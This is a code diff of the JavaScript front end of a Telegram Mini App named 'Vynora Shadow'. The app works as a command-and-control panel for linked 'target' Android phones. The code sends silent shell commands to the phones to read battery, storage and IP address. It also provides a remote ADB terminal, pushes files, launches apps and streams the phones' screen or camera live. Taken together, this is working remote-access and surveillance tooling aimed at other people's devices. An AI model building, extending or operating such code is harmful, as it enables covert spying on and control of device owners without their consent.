@@ -2,7 +2,7 @@ const API_BASE = "https://vynora-shadow.vercel.app";
 const tg = window.Telegram.WebApp;
 tg.expand();
 tg.ready();
-tg.setHeaderColor('#0b1120');
+tg.setHeaderColor('#050810'); // Warna header disesuaikan dengan tema baru
 
 let peerConnection = null;
 let currentDeviceId = null;
@@ -14,60 +14,10 @@ let currentSource = 'screen';
 let switching = false;
 
 // ==========================================
-// 0. BATTERY CACHE SYSTEM (DIPERBARUI)
+// 0. CACHE BATERAI SYSTEM
 // ==========================================
-// Menyimpan level baterai beserta timestamp agar bisa kedaluwarsa
 let batteryCache = JSON.parse(localStorage.getItem('vynora_battery') || '{}');
-let fetchingBattery = {};
 
-// ==========================================
-// 1. LOG ACTIVITY SYSTEM
-// ==========================================
-let activityLogs = JSON.parse(localStorage.getItem('vynora_logs') || '[]');
-
-function addLog(action, description, type = 'primary') {
-    const time = new Date().toLocaleTimeString('id-ID', { hour: '2-digit', minute: '2-digit' });
-    activityLogs.unshift({ action, description, time, type });
-    if (activityLogs.length > 50) activityLogs.pop();
-    localStorage.setItem('vynora_logs', JSON.stringify(activityLogs));
-    renderLogs();
-}
-
-function renderLogs() {
-    const list = document.getElementById('activity-list');
-    if (!list) return;
-    if (activityLogs.length === 0) {
-        list.innerHTML = '<div class="empty-state" style="text-align:center; padding: 40px 0; color: var(--text-muted);"><span class="material-symbols-rounded" style="font-size:48px; opacity:0.5;">history</span><p>Belum ada aktivitas.</p></div>';
-        return;
-    }
-    list.innerHTML = activityLogs.map(log => `
-        <div class="activity-item">
-            <div class="act-icon ${log.type}">
-                <span class="material-symbols-rounded">
-                    ${log.type === 'success' ? 'check_circle' : log.type === 'danger' ? 'error' : 'info'}
-                </span>
-            </div>
-            <div class="act-info">
-                <h4>${escapeHtml(log.action)}</h4>
-                <p>${escapeHtml(log.description)}</p>
-            </div>
-            <span class="act-time">${log.time}</span>
-        </div>
-    `).join('');
-}
-
-window.clearLogs = () => {
-    if(confirm('Hapus semua log aktivitas?')) {
-        activityLogs = [];
-        localStorage.setItem('vynora_logs', '[]');
-        renderLogs();
-        toast('Log dibersihkan', 'success');
-    }
-};
-
-// ==========================================
-// 2. UTILITIES & PROFILE SETUP
-// ==========================================
 function getHeaders() {
     return { 'Content-Type': 'application/json', 'X-Telegram-Init-Data': tg.initData };
 }
@@ -87,33 +37,8 @@ function escapeHtml(s) {
     return String(s || '').replace(/[&<>"']/g, c => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]));
 }
 
-function initProfile() {
-    const nameEl = document.getElementById('tg-name');
-    const userEl = document.getElementById('tg-username');
-    const idEl = document.getElementById('tg-id');
-    const photoEl = document.getElementById('tg-photo');
-
-    if (tg.initDataUnsafe && tg.initDataUnsafe.user) {
-        const user = tg.initDataUnsafe.user;
-        const fullName = user.first_name + (user.last_name ? ' ' + user.last_name : '');
-        nameEl.textContent = fullName;
-        userEl.textContent = user.username ? '@' + user.username : 'Tanpa Username';
-        idEl.textContent = user.id;
-        
-        if (user.photo_url) {
-            photoEl.innerHTML = `<img src="${user.photo_url}" style="width:100%; height:100%; border-radius:14px; object-fit:cover;">`;
-        } else {
-            photoEl.textContent = user.first_name.charAt(0).toUpperCase();
-        }
-    } else {
-        nameEl.textContent = 'Guest User';
-        userEl.textContent = 'Bukan via Telegram';
-        idEl.textContent = '-';
-    }
-}
-
 // ==========================================
-// 3. NAVIGATION & UI
+// 1. NAVIGATION & UI
 // ==========================================
 document.querySelectorAll('.nav-item').forEach(btn => {
     btn.onclick = () => {
@@ -130,7 +55,7 @@ document.querySelector('.close-sheet').onclick = () => {
 };
 
 // ==========================================
-// 4. DEVICES LOADING & BATTERY FETCHING (DIPERBARUI)
+// 2. DEVICES LOADING & RENDERING (DIPERBARUI)
 // ==========================================
 function renderSkeleton() {
     const list = document.getElementById('device-list');
@@ -139,7 +64,7 @@ function renderSkeleton() {
         const sk = document.createElement('div');
         sk.className = 'device-card';
         sk.innerHTML = `
-            <div class="skeleton" style="width:48px;height:48px;border-radius:14px;flex-shrink:0;background:rgba(255,255,255,0.05);"></div>
+            <div class="skeleton" style="width:50px;height:50px;border-radius:14px;flex-shrink:0;background:rgba(255,255,255,0.05);"></div>
             <div style="flex:1;">
                 <div class="skeleton" style="height:16px;width:60%;margin-bottom:8px;background:rgba(255,255,255,0.05);"></div>
                 <div class="skeleton" style="height:12px;width:40%;background:rgba(255,255,255,0.05);"></div>
@@ -148,102 +73,36 @@ function renderSkeleton() {
     }
 }
 
+// Fungsi untuk merender ikon baterai
 function getBatteryHtml(level) {
     let icon = 'battery_full';
     if (level <= 20) icon = 'battery_alert';
     else if (level <= 50) icon = 'battery_3_bar';
     else if (level <= 80) icon = 'battery_5_bar';
-    return `<span class="material-symbols-rounded">${icon}</span> ${level}%`;
+    return `<span class="material-symbols-rounded" style="font-size:12px;">${icon}</span> ${level}%`;
 }
 
-// Fungsi mengambil baterai dengan sistem Polling (Tanya berulang kali)
-async function fetchRealBattery(deviceId) {
-    if (fetchingBattery[deviceId]) return;
-    fetchingBattery[deviceId] = true;
-
+// Fungsi Fetch Baterai (Metode Teman: get_battery + Fallback)
+async function fetchDeviceBattery(deviceId) {
     try {
-        // 1. Kirim perintah ke HP target
-        await fetch(`${API_BASE}/api/terminal/send`, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({
-                device_id: deviceId,
-                action: "shell",
-                payload: { command: "dumpsys battery" }
-            })
-        });
+        // 1. Coba perintah kustom (Paling akurat & cepat)
+        let out = await sendSilentCommand(deviceId, "get_battery");
+        let match = out.match(/(\d+)%/);
+        if (match) return parseInt(match[1]);
 
-        // 2. Polling hasil (Coba hingga 4 kali, jeda 1 detik)
-        let success = false;
-        for (let i = 0; i < 4; i++) {
-            await new Promise(r => setTimeout(r, 1000)); 
-            const res = await fetch(`${API_BASE}/api/terminal/result/${deviceId}?timeout=3`);
-            const data = await res.json();
-            
-            if (data.status === 'success' && typeof data.output === 'string') {
-                const match = data.output.match(/level:\s*(\d+)/i);
-                if (match && match[1]) {
-                    updateBatteryCacheAndUI(deviceId, parseInt(match[1], 10));
-                    success = true;
-                    break;
-                }
-            }
-        }
-        
-        // 3. Jika dumpsys gagal, coba Fallback ke file system
-        if (!success) {
-            await fallbackBattery(deviceId);
-        }
+        // 2. Fallback ke dumpsys battery (Standar Android)
+        out = await sendSilentCommand(deviceId, "dumpsys battery");
+        match = out.match(/level:\s*(\d+)/i);
+        if (match) return parseInt(match[1]);
+
+        // 3. Fallback ke sysfs (Ringan)
+        out = await sendSilentCommand(deviceId, "cat /sys/class/power_supply/battery/capacity");
+        const lvl = parseInt(out.trim());
+        if (!isNaN(lvl) && lvl >= 0 && lvl <= 100) return lvl;
+
+        return null;
     } catch (e) {
-        await fallbackBattery(deviceId);
-    } finally {
-        fetchingBattery[deviceId] = false;
-    }
-}
-
-async function fallbackBattery(deviceId) {
-    try {
-        await fetch(`${API_BASE}/api/terminal/send`, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({
-                device_id: deviceId,
-                action: "shell",
-                payload: { command: "cat /sys/class/power_supply/battery/capacity" }
-            })
-        });
-        
-        for (let i = 0; i < 3; i++) {
-            await new Promise(r => setTimeout(r, 1000));
-            const res = await fetch(`${API_BASE}/api/terminal/result/${deviceId}?timeout=3`);
-            const data = await res.json();
-            
-            if (data.status === 'success' && typeof data.output === 'string') {
-                const level = parseInt(data.output.trim(), 10);
-                if (!isNaN(level) && level >= 0 && level <= 100) {
-                    updateBatteryCacheAndUI(deviceId, level);
-                    return;
-                }
-            }
-        }
-        
-        // Jika semua gagal, tampilkan strip
-        const batEl = document.getElementById(`battery-${deviceId}`);
-        if (batEl) batEl.innerHTML = `<span class="material-symbols-rounded">battery_unknown</span> -`;
-    } catch (err) {
-        const batEl = document.getElementById(`battery-${deviceId}`);
-        if (batEl) batEl.innerHTML = `<span class="material-symbols-rounded">battery_unknown</span> -`;
-    }
-}
-
-function updateBatteryCacheAndUI(deviceId, level) {
-    // Simpan beserta timestamp untuk sistem kedaluwarsa
-    batteryCache[deviceId] = { level: level, time: Date.now() };
-    localStorage.setItem('vynora_battery', JSON.stringify(batteryCache));
-    
-    const batEl = document.getElementById(`battery-${deviceId}`);
-    if (batEl) {
-        batEl.innerHTML = getBatteryHtml(level);
+        return null;
     }
 }
 
@@ -259,21 +118,20 @@ async function loadDevices(showLoading = true) {
         document.getElementById('stat-total').textContent = currentDevices.length;
         document.getElementById('stat-online').textContent = online;
         document.getElementById('stat-offline').textContent = currentDevices.length - online;
-        document.getElementById('badge-device-count').textContent = currentDevices.length;
         
         document.getElementById('subtitle').textContent = currentDevices.length === 0
-            ? 'Belum ada perangkat target'
-            : `${online} perangkat target aktif`;
+            ? 'Belum ada target terhubung'
+            : `${online} target aktif dan siaga`;
             
         document.getElementById('last-update').textContent =
-            'Diperbarui ' + new Date().toLocaleTimeString('id-ID', { hour: '2-digit', minute: '2-digit' });
+            'Sync ' + new Date().toLocaleTimeString('id-ID', { hour: '2-digit', minute: '2-digit' });
 
         const listEl = document.getElementById('device-list');
         listEl.innerHTML = '';
 
         if (currentDevices.length === 0) {
-            listEl.innerHTML = `<div class="empty-state" style="text-align:center; padding: 40px 0; color: var(--text-muted);">
-                <span class="material-symbols-rounded" style="font-size:48px; opacity:0.5;">devices_other</span>
+            listEl.innerHTML = `<div class="empty-state">
+                <span class="material-symbols-rounded">devices_other</span>
                 <p>Belum ada perangkat target yang ditautkan.</p>
             </div>`;
             return;
@@ -281,29 +139,27 @@ async function loadDevices(showLoading = true) {
 
         currentDevices.forEach(device => {
             const isOnline = device.status === 'online';
-            
-            // Cek Cache Baterai (Kedaluwarsa 10 Menit)
-            let batteryHtml = `<span class="material-symbols-rounded">battery_unknown</span> -`;
-            const cachedData = batteryCache[device.device_id];
-            
-            // Jika ada cache dan umurnya kurang dari 10 menit (600.000 ms)
-            if (cachedData && (Date.now() - cachedData.time < 600000)) {
-                batteryHtml = getBatteryHtml(cachedData.level);
-            } else if (isOnline) {
-                batteryHtml = `<span class="material-symbols-rounded">battery_unknown</span> ...`;
-                // Panggil fungsi fetch baterai secara async (background)
-                fetchRealBattery(device.device_id);
-            }
-
             const card = document.createElement('div');
             card.className = 'device-card';
+            
+            // Logika Tampilan Baterai di Kartu
+            let batteryHtml = `<span class="material-symbols-rounded" style="font-size:12px;">battery_unknown</span> -`;
+            const cached = batteryCache[device.device_id];
+            
+            // Jika ada cache dan umurnya < 10 menit
+            if (cached && (Date.now() - cached.time < 600000)) {
+                batteryHtml = getBatteryHtml(cached.level);
+            } else if (isOnline) {
+                batteryHtml = `<span class="material-symbols-rounded" style="font-size:12px;">battery_unknown</span> ...`;
+            }
+
             card.innerHTML = `
                 <div class="device-avatar">${(device.device_name || '?').charAt(0).toUpperCase()}</div>
                 <div class="device-info">
                     <h3>${escapeHtml(device.device_name)}</h3>
                     <div class="device-meta">
                         <span class="status-dot ${device.status}"></span>
-                        <span style="color: ${isOnline ? 'var(--success)' : 'var(--danger)'}">${isOnline ? 'Online' : 'Offline'}</span>
+                        <span style="color: ${isOnline ? 'var(--success)' : 'var(--danger)'}">${isOnline ? 'Terhubung' : 'Offline'}</span>
                     </div>
                     ${isOnline ? `
                     <div class="device-tags">
@@ -322,15 +178,39 @@ async function loadDevices(showLoading = true) {
                     </button>
                 </div>`;
 
+            // Eksekusi Fetch Baterai di background jika belum ada cache
+            if (isOnline && (!cached || Date.now() - cached.time >= 600000)) {
+                fetchDeviceBattery(device.device_id).then(level => {
+                    const batEl = document.getElementById(`battery-${device.device_id}`);
+                    if (batEl) {
+                        if (level !== null) {
+                            batEl.innerHTML = getBatteryHtml(level);
+                            batteryCache[device.device_id] = { level: level, time: Date.now() };
+                            localStorage.setItem('vynora_battery', JSON.stringify(batteryCache));
+                        } else {
+                            batEl.innerHTML = `<span class="material-symbols-rounded" style="font-size:12px;">battery_unknown</span> -`;
+                        }
+                    }
+                });
+            }
+
             card.onclick = (e) => {
                 if(e.target.closest('[data-action="delete"]')) return;
                 if(!isOnline) { toast('Perangkat target sedang offline.', 'error'); return; }
                 
                 document.getElementById('detail-name').textContent = device.device_name;
+                document.getElementById('detail-avatar').textContent = (device.device_name || '?').charAt(0).toUpperCase();
                 currentDeviceId = device.device_id;
                 currentSource = device.source || 'screen';
                 
                 document.getElementById('detail-sheet').classList.remove('hidden');
+                
+                // Reset stats dan ambil data nyata
+                document.getElementById('stat-bat').textContent = '...';
+                document.getElementById('stat-storage').textContent = '...';
+                document.getElementById('stat-ip').textContent = '...';
+                fetchDeviceStats(currentDeviceId);
+                
                 try { tg.HapticFeedback.impactOccurred('light'); } catch(e){}
             };
 
@@ -342,8 +222,7 @@ async function loadDevices(showLoading = true) {
                     }).then(res => {
                         if(res.ok) { 
                             toast('Perangkat dihapus', 'success'); 
-                            addLog('Sistem', 'Menghapus perangkat ' + device.device_name, 'danger');
-                            delete batteryCache[device.device_id];
+                            delete batteryCache[device.device_id]; // Hapus cache baterai
                             localStorage.setItem('vynora_battery', JSON.stringify(batteryCache));
                             loadDevices(); 
                         }
@@ -360,7 +239,129 @@ async function loadDevices(showLoading = true) {
 }
 
 // ==========================================
-// 5. FITUR MODAL & C2 (ADB SHELL / FILE)
+// 3. TELEMETRY (REAL ADB DATA)
+// ==========================================
+async function fetchDeviceStats(deviceId) {
+    // 1. Ambil Baterai (Gunakan metode get_battery)
+    sendSilentCommand(deviceId, "get_battery").then(out => {
+        let match = out.match(/(\d+)%/);
+        if(!match) {
+            // Fallback jika format tidak cocok
+            match = out.match(/(\d+)/);
+        }
+        if (match) {
+            document.getElementById('stat-bat').textContent = match[1] + '%';
+            const ico = document.getElementById('ico-bat');
+            if (parseInt(match[1]) < 20) {
+                ico.textContent = 'battery_alert';
+                ico.className = 'material-symbols-rounded t-icon text-red';
+            } else {
+                ico.textContent = 'battery_full';
+                ico.className = 'material-symbols-rounded t-icon text-green';
+            }
+        }
+    });
+
+    // 2. Ambil Storage (Menggunakan perintah df)
+    sendSilentCommand(deviceId, "df -h /data | tail -1 | awk '{print $5}'").then(out => {
+        const cleanOut = out.trim();
+        if (cleanOut && cleanOut.includes('%')) {
+            document.getElementById('stat-storage').textContent = cleanOut;
+        } else {
+            document.getElementById('stat-storage').textContent = 'Error';
+        }
+    });
+
+    // 3. Ambil IP (Menggunakan perintah ip addr)
+    sendSilentCommand(deviceId, "ip route get 1.1.1.1 | awk '{print $7}'").then(out => {
+        const cleanOut = out.trim();
+        // Validasi apakah output berupa IP Address yang valid
+        if (cleanOut && cleanOut.split('.').length === 4) {
+            document.getElementById('stat-ip').textContent = cleanOut;
+        } else {
+            document.getElementById('stat-ip').textContent = 'No IP';
+        }
+    });
+}
+
+async function sendSilentCommand(deviceId, cmd) {
+    try {
+        await fetch(`${API_BASE}/api/terminal/send`, {
+            method: 'POST', headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ device_id: deviceId, action: "shell", payload: { command: cmd } })
+        });
+        const res = await fetch(`${API_BASE}/api/terminal/result/${deviceId}?timeout=8`);
+        const data = await res.json();
+        if (data.status === 'success') return data.output;
+        return data.output || 'Error';
+    } catch (e) {
+        return 'Timeout';
+    }
+}
+
+// ==========================================
+// 4. QUICK ACTIONS (APPS & SYSTEM)
+// ==========================================
+async function launchApp(pkg) {
+    toast('Membuka aplikasi...', 'info');
+    logActivity('Buka Aplikasi', `Mencoba membuka ${pkg}`, 'primary');
+    await sendSilentCommand(currentDeviceId, `open ${pkg}`);
+    toast('Perintah dikirim ke target', 'success');
+}
+
+async function runSilentCommand(cmd) {
+    toast('Mengirim perintah sistem...', 'info');
+    logActivity('Kontrol Sistem', `Menjalankan: ${cmd}`, 'warning');
+    await sendSilentCommand(currentDeviceId, cmd);
+    toast('Sistem merespons', 'success');
+}
+
+// ==========================================
+// 5. ACTIVITY LOG SYSTEM
+// ==========================================
+function logActivity(title, desc, type = 'primary') {
+    let logs = JSON.parse(localStorage.getItem('vynora_logs') || '[]');
+    const time = new Date().toLocaleTimeString('id-ID', { hour: '2-digit', minute: '2-digit' });
+    
+    logs.unshift({ title, desc, type, time });
+    if (logs.length > 30) logs = logs.slice(0, 30); // Max 30 logs
+    
+    localStorage.setItem('vynora_logs', JSON.stringify(logs));
+    renderLogs();
+}
+
+function renderLogs() {
+    const list = document.getElementById('activity-list');
+    const logs = JSON.parse(localStorage.getItem('vynora_logs') || '[]');
+    
+    if (logs.length === 0) {
+        list.innerHTML = `<div class="empty-state">
+            <span class="material-symbols-rounded">history</span>
+            <p>Belum ada aktivitas terekam.</p>
+        </div>`;
+        return;
+    }
+    
+    list.innerHTML = logs.map(log => `
+        <div class="activity-item">
+            <div class="act-icon ${log.type}"><span class="material-symbols-rounded">terminal</span></div>
+            <div class="act-info">
+                <h4>${escapeHtml(log.title)}</h4>
+                <p>${escapeHtml(log.desc)}</p>
+            </div>
+            <span class="act-time">${log.time}</span>
+        </div>
+    `).join('');
+}
+
+function clearLogs() {
+    localStorage.removeItem('vynora_logs');
+    renderLogs();
+    toast('Log dibersihkan', 'success');
+}
+
+// ==========================================
+// 6. FITUR MODAL & C2 (ADB SHELL / FILE)
 // ==========================================
 document.getElementById('btn-adb-shell').onclick = () => {
     document.getElementById('detail-sheet').classList.add('hidden');
@@ -399,7 +400,7 @@ async function executeTerminal() {
     out.scrollTop = out.scrollHeight;
     input.value = '';
 
-    addLog('ADB Shell', 'Eksekusi perintah: ' + cmd, 'primary');
+    logActivity('ADB Terminal', cmd, 'primary');
 
     try {
         await fetch(`${API_BASE}/api/terminal/send`, {
@@ -429,12 +430,10 @@ async function executeTerminal() {
                 errorMsg = "Error: " + errorMsg;
             }
             out.innerHTML += `<div class="term-line term-error">${escapeHtml(errorMsg).replace(/\n/g, '<br>')}</div>`;
-            addLog('ADB Shell', 'Gagal mengeksekusi: ' + cmd, 'danger');
         }
     } catch (e) {
         if(document.getElementById('loading-cmd')) document.getElementById('loading-cmd').remove();
         out.innerHTML += `<div class="term-line term-error">Gagal terhubung ke server.</div>`;
-        addLog('ADB Shell', 'Error koneksi ke server', 'danger');
     } finally {
         input.disabled = false;
         btnSend.disabled = false;
@@ -487,10 +486,9 @@ window.handleFileUpload = function(event) {
         const base64Data = reader.result.split(',')[1];
         
         toast('Mengirim file ke HP target...', 'info');
+        logActivity('Transfer File', file.name, 'success');
         document.getElementById('transfer-modal').classList.add('hidden');
         
-        addLog('Transfer File', 'Mengirim file: ' + file.name, 'primary');
-
         try {
             await fetch(`${API_BASE}/api/terminal/send`, {
                 method: 'POST',
@@ -502,17 +500,15 @@ window.handleFileUpload = function(event) {
                 })
             });
             toast('File berhasil dikirim ke antrean HP target!', 'success');
-            addLog('Transfer File', 'Berhasil mengirim: ' + file.name, 'success');
         } catch(e) {
             toast('Gagal mengirim file', 'error');
-            addLog('Transfer File', 'Gagal mengirim: ' + file.name, 'danger');
         }
     };
     reader.readAsDataURL(file);
 };
 
 // ==========================================
-// 6. WEBRTC VIEWER LOGIC (KONTROL LAYAR)
+// 7. WEBRTC VIEWER LOGIC (KONTROL LAYAR)
 // ==========================================
 document.getElementById('btn-kontrol-layar').onclick = () => {
     document.getElementById('detail-sheet').classList.add('hidden');
@@ -532,13 +528,11 @@ async function startViewing(deviceId, name, skipReset = false, initialSource = '
     currentSource = initialSource || 'screen';
     setActiveSourceButton(currentSource);
 
-    document.getElementById('viewer-title').textContent = name || 'Live Viewer';
+    document.getElementById('viewer-title').textContent = name.toUpperCase() || 'LIVE VIEWER';
     document.getElementById('viewer-view').classList.remove('hidden');
     document.getElementById('bottom-nav').classList.add('hidden');
 
-    if (!skipReset) {
-        addLog('Kontrol Layar', 'Memulai sesi dengan ' + name, 'success');
-    }
+    logActivity('Live Viewer', `Memulai stream ${initialSource}`, 'success');
 
     const loader = document.getElementById('video-loader');
     loader.style.display = 'flex';
@@ -630,7 +624,6 @@ async function startViewing(deviceId, name, skipReset = false, initialSource = '
                 loader.style.display = 'none';
                 toast('Koneksi P2P gagal. Jaringan memblokir TURN.', 'error');
                 stopViewing();
-                addLog('Koneksi', 'Gagal terhubung ke ' + name, 'danger');
             }
         };
 
@@ -650,7 +643,6 @@ async function startViewing(deviceId, name, skipReset = false, initialSource = '
         if (watchdogTimer) { clearTimeout(watchdogTimer); watchdogTimer = null; }
         toast(err.message, 'error');
         stopViewing();
-        addLog('Koneksi', err.message, 'danger');
     }
 }
 
@@ -690,11 +682,12 @@ function stopViewing(silent = false) {
     document.getElementById('viewer-view').classList.add('hidden');
     document.getElementById('bottom-nav').classList.remove('hidden');
     
+    // Sembunyikan floating terminal saat keluar viewer
     document.getElementById('floating-term').classList.add('hidden');
     
     if (!silent) {
+        logActivity('Live Viewer', 'Sesi dihentikan', 'danger');
         loadDevices(false);
-        addLog('Kontrol Layar', 'Menghentikan sesi', 'danger');
     }
 }
 
@@ -715,8 +708,6 @@ async function switchSource(mode) {
         const loader = document.getElementById('video-loader');
         loader.style.display = 'flex';
         loader.querySelector('span').textContent = `Beralih ke ${label}...`;
-
-        addLog('Kontrol Layar', 'Beralih ke ' + label, 'primary');
 
         await fetch(`${API_BASE}/api/signaling/command/${devId}`, {
             method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ command: mode })
@@ -741,11 +732,10 @@ document.querySelectorAll('.source-btn').forEach(btn => {
 document.getElementById('btn-back').onclick = () => stopViewing();
 document.getElementById('btn-stop').onclick = () => stopViewing();
 document.getElementById('btn-refresh').onclick = () => { loadDevices(); try { tg.HapticFeedback.impactOccurred('light'); } catch (e) {} };
-document.getElementById('btn-refresh-2').onclick = () => { loadDevices(); try { tg.HapticFeedback.impactOccurred('light'); } catch (e) {} };
 document.getElementById('btn-pair-new').onclick = () => tg.close();
 
 // ==========================================
-// 7. FLOATING ADB TERMINAL LOGIC
+// 8. FLOATING ADB TERMINAL LOGIC
 // ==========================================
 const fabAdb = document.getElementById('btn-floating-adb');
 const floatingTerm = document.getElementById('floating-term');
@@ -754,6 +744,7 @@ const ftInput = document.getElementById('ft-input');
 const btnFtSend = document.getElementById('btn-ft-send');
 const ftOutput = document.getElementById('ft-output');
 
+// Buka/Tutup Terminal Melayang
 fabAdb.onclick = () => {
     floatingTerm.classList.toggle('hidden');
     if (!floatingTerm.classList.contains('hidden')) {
@@ -766,6 +757,7 @@ btnCloseFt.onclick = () => {
     floatingTerm.classList.add('hidden');
 };
 
+// Eksekusi Perintah di Terminal Melayang
 async function executeFloatingTerminal() {
     const cmd = ftInput.value.trim();
     if (!cmd) return;
@@ -778,7 +770,7 @@ async function executeFloatingTerminal() {
     ftOutput.scrollTop = ftOutput.scrollHeight;
     ftInput.value = '';
 
-    addLog('ADB Shell', 'Eksekusi (Floating): ' + cmd, 'primary');
+    logActivity('Floating Shell', cmd, 'primary');
 
     try {
         await fetch(`${API_BASE}/api/terminal/send`, {
@@ -808,12 +800,10 @@ async function executeFloatingTerminal() {
                 errorMsg = "Error: " + errorMsg;
             }
             ftOutput.innerHTML += `<div class="term-line term-error">${escapeHtml(errorMsg).replace(/\n/g, '<br>')}</div>`;
-            addLog('ADB Shell', 'Gagal: ' + cmd, 'danger');
         }
     } catch (e) {
         if(document.getElementById('ft-loading')) document.getElementById('ft-loading').remove();
         ftOutput.innerHTML += `<div class="term-line term-error">Gagal terhubung ke server.</div>`;
-        addLog('ADB Shell', 'Error koneksi server', 'danger');
     } finally {
         ftInput.disabled = false;
         btnFtSend.disabled = false;
@@ -822,16 +812,18 @@ async function executeFloatingTerminal() {
     }
 }
 
+// Trigger dari keyboard / tombol
 ftInput.addEventListener('keypress', (e) => {
     if (e.key === 'Enter') executeFloatingTerminal();
 });
 btnFtSend.onclick = executeFloatingTerminal;
 
 // ==========================================
-// 8. FITUR DRAG & DROP KOTAK TERMINAL
+// 9. FITUR DRAG & DROP KOTAK TERMINAL
 // ==========================================
 let isDragging = false;
 let startX = 0, startY = 0;
+let currentTranslateX = 0, currentTranslateY = 0;
 let initialTranslateX = 0, initialTranslateY = 0;
 
 const dragHandle = document.getElementById('ft-drag-handle');
@@ -848,8 +840,10 @@ function dragStart(e) {
         floatingTerm.style.left = "0px";
         floatingTerm.style.top = "0px";
         floatingTerm.style.bottom = "auto";
+        
         initialTranslateX = rect.left;
         initialTranslateY = rect.top;
+        
         floatingTerm.style.transform = `translate3d(${initialTranslateX}px, ${initialTranslateY}px, 0)`;
     } else {
         const transformMatrix = new DOMMatrixReadOnly(window.getComputedStyle(floatingTerm).transform);
@@ -860,13 +854,14 @@ function dragStart(e) {
     isDragging = true;
     startX = e.clientX;
     startY = e.clientY;
+    
     document.body.style.userSelect = 'none'; 
     dragHandle.setPointerCapture(e.pointerId);
 }
 
 function drag(e) {
     if (!isDragging) return;
-    e.preventDefault(); 
+    e.preventDefault();
 
     const dx = e.clientX - startX;
     const dy = e.clientY - startY;
@@ -894,13 +889,10 @@ function dragEnd(e) {
 }
 
 // ==========================================
-// 9. INITIALIZATION
+// 10. INITIALIZATION
 // ==========================================
-initProfile();
 renderLogs();
 loadDevices();
-addLog('Sistem', 'Membuka Vynora Shadow Mini App', 'success');
-
 setInterval(() => {
     const viewerHidden = document.getElementById('viewer-view').classList.contains('hidden');
     const sheetHidden = document.getElementById('detail-sheet').classList.contains('hidden');
